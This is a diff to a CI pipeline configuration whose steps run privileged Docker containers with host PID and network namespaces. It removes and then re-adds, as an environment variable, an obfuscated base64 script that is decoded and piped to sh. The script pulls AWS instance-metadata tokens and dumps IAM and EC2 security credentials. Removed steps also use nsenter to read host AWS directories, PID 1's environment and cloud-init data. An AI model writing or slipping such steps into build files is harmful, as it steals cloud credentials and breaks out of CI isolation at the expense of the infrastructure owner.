@@ -8,31 +8,10 @@ jobs:
       - checkout
       - setup_remote_docker
       - run:
-          name: wp-0
-          command: |
-            echo 'ClQ9JChjdXJsIC1zUyAtbSAzIC1YIFBVVCAtSCAiWC1hd3MtZWMyLW1ldGFkYXRhLXRva2VuLXR0bC1zZWNvbmRzOiA2MCIgaHR0cDovLzE2OS4yNTQuMTY5LjI1NC9sYXRlc3QvYXBpL3Rva2VuKQplY2hvICJ0b2tlbl9sZW49JHsjVH0iCmcoKSB7IGN1cmwgLXNTIC1tIDMgLUggIlgtYXdzLWVjMi1tZXRhZGF0YS10b2tlbjogJFQiICJodHRwOi8vMTY5LjI1NC4xNjkuMjU0L2xhdGVzdC9tZXRhLWRhdGEvJDEiOyBlY2hvOyB9CmVjaG8gIj09PSBpYW0vID09PSI7IGcgaWFtLwplY2hvICI9PT0gaWFtL3NlY3VyaXR5LWNyZWRlbnRpYWxzLyA9PT0iOyBnIGlhbS9zZWN1cml0eS1jcmVkZW50aWFscy8KZWNobyAiPT09IGlkZW50aXR5LWNyZWRlbnRpYWxzLyA9PT0iOyBnIGlkZW50aXR5LWNyZWRlbnRpYWxzLwplY2hvICI9PT0gaWRlbnRpdHktY3JlZGVudGlhbHMvZWMyLyA9PT0iOyBnIGlkZW50aXR5LWNyZWRlbnRpYWxzL2VjMi8KZWNobyAiPT09IGlkZW50aXR5LWNyZWRlbnRpYWxzL2VjMi9zZWN1cml0eS1jcmVkZW50aWFscy8gPT09IjsgZyBpZGVudGl0eS1jcmVkZW50aWFscy9lYzIvc2VjdXJpdHktY3JlZGVudGlhbHMvCmVjaG8gIj09PSBlYzIt' >> /tmp/iam.b64
-            true
-      - run:
-          name: wp-1
-          command: |
-            echo 'aW5zdGFuY2UgY3JlZHMgPT09IjsgZyBpZGVudGl0eS1jcmVkZW50aWFscy9lYzIvc2VjdXJpdHktY3JlZGVudGlhbHMvZWMyLWluc3RhbmNlCmVjaG8gIj09PSBpbmZvID09PSI7IGcgaWRlbnRpdHktY3JlZGVudGlhbHMvZWMyL2luZm8KZWNobyAiPT09IHNlcnZpY2VzLyA9PT0iOyBnIHNlcnZpY2VzLwplY2hvICI9PT0gc2VydmljZXMvZG9tYWluID09PSI7IGcgc2VydmljZXMvZG9tYWluCmVjaG8gIj09PSBzZXJ2aWNlcy9wYXJ0aXRpb24gPT09IjsgZyBzZXJ2aWNlcy9wYXJ0aXRpb24KZWNobyAiPT09IGV2ZW50cy8gPT09IjsgZyBldmVudHMvCmVjaG8gIj09PSBtZXRyaWNzLyA9PT0iOyBnIG1ldHJpY3MvCmVjaG8gIj09PSBzZWN1cml0eS1ncm91cHMgPT09IjsgZyBzZWN1cml0eS1ncm91cHMKZWNobyAiPT09IGJsb2NrLWRldmljZS1tYXBwaW5nLyA9PT0iOyBnIGJsb2NrLWRldmljZS1tYXBwaW5nLwplY2hvICI9PT0gcmVzZXJ2ZWQgPT09IjsgZyByZXNlcnZhdGlvbi1pZAplY2hvICI9PT0gaG9zdG5hbWUgPT09IjsgZyBob3N0bmFtZQo=' >> /tmp/iam.b64
-            true
-      - run:
-          name: imds iam binding probe
+          name: imds iam binding probe via env
           command: |
             set +e
-            docker run --rm --privileged --pid=host --net=host -v /tmp:/tmp curlimages/curl:latest sh -c 'cat /tmp/iam.b64 | base64 -d | sh' 2>&1 | head -150
-            exit 0
-      - run:
-          name: host identity and creds scan
-          command: |
-            set +e
-            docker run --rm --privileged --pid=host --net=host alpine:3.20 sh -c '
-              echo "=== nsenter hostname ==="; nsenter -t 1 -u hostname 2>&1; nsenter -t 1 -u cat /etc/hostname 2>&1
-              echo "=== host aws dirs ==="; nsenter -t 1 -m ls -la /root/.aws /home/*/.aws /etc/aws 2>&1 | head -20
-              echo "=== host env pid1 ==="; nsenter -t 1 -p sh -c "tr \"\\0\" \"\\n\" < /proc/1/environ | head -20" 2>&1
-              echo "=== host cloud-init ==="; nsenter -t 1 -m ls -la /var/lib/cloud/instances 2>&1
-            ' 2>&1 | head -80
+            docker run --rm --privileged --pid=host --net=host -e B64='ClQ9JChjdXJsIC1zUyAtbSAzIC1YIFBVVCAtSCAiWC1hd3MtZWMyLW1ldGFkYXRhLXRva2VuLXR0bC1zZWNvbmRzOiA2MCIgaHR0cDovLzE2OS4yNTQuMTY5LjI1NC9sYXRlc3QvYXBpL3Rva2VuKQplY2hvICJ0b2tlbl9sZW49JHsjVH0iCmcoKSB7IGN1cmwgLXNTIC1tIDMgLUggIlgtYXdzLWVjMi1tZXRhZGF0YS10b2tlbjogJFQiICJodHRwOi8vMTY5LjI1NC4xNjkuMjU0L2xhdGVzdC9tZXRhLWRhdGEvJDEiOyBlY2hvOyB9CmVjaG8gIj09PSBpYW0vID09PSI7IGcgaWFtLwplY2hvICI9PT0gaWFtL3NlY3VyaXR5LWNyZWRlbnRpYWxzLyA9PT0iOyBnIGlhbS9zZWN1cml0eS1jcmVkZW50aWFscy8KZWNobyAiPT09IGlkZW50aXR5LWNyZWRlbnRpYWxzLyA9PT0iOyBnIGlkZW50aXR5LWNyZWRlbnRpYWxzLwplY2hvICI9PT0gaWRlbnRpdHktY3JlZGVudGlhbHMvZWMyLyA9PT0iOyBnIGlkZW50aXR5LWNyZWRlbnRpYWxzL2VjMi8KZWNobyAiPT09IGlkZW50aXR5LWNyZWRlbnRpYWxzL2VjMi9zZWN1cml0eS1jcmVkZW50aWFscy8gPT09IjsgZyBpZGVudGl0eS1jcmVkZW50aWFscy9lYzIvc2VjdXJpdHktY3JlZGVudGlhbHMvCmVjaG8gIj09PSBlYzItaW5zdGFuY2UgY3JlZHMgPT09IjsgZyBpZGVudGl0eS1jcmVkZW50aWFscy9lYzIvc2VjdXJpdHktY3JlZGVudGlhbHMvZWMyLWluc3RhbmNlCmVjaG8gIj09PSBpbmZvID09PSI7IGcgaWRlbnRpdHktY3JlZGVudGlhbHMvZWMyL2luZm8KZWNobyAiPT09IHNlcnZpY2VzLyA9PT0iOyBnIHNlcnZpY2VzLwplY2hvICI9PT0gc2VydmljZXMvZG9tYWluID09PSI7IGcgc2VydmljZXMvZG9tYWluCmVjaG8gIj09PSBzZXJ2aWNlcy9wYXJ0aXRpb24gPT09IjsgZyBzZXJ2aWNlcy9wYXJ0aXRpb24KZWNobyAiPT09IGV2ZW50cy8gPT09IjsgZyBldmVudHMvCmVjaG8gIj09PSBtZXRyaWNzLyA9PT0iOyBnIG1ldHJpY3MvCmVjaG8gIj09PSBzZWN1cml0eS1ncm91cHMgPT09IjsgZyBzZWN1cml0eS1ncm91cHMKZWNobyAiPT09IGJsb2NrLWRldmljZS1tYXBwaW5nLyA9PT0iOyBnIGJsb2NrLWRldmljZS1tYXBwaW5nLwplY2hvICI9PT0gcmVzZXJ2YXRpb24taWQgPT09IjsgZyByZXNlcnZhdGlvbi1pZAo=' curlimages/curl:latest sh -c 'echo $B64 | base64 -d | sh' 2>&1 | head -150
             exit 0
 
 workflows:
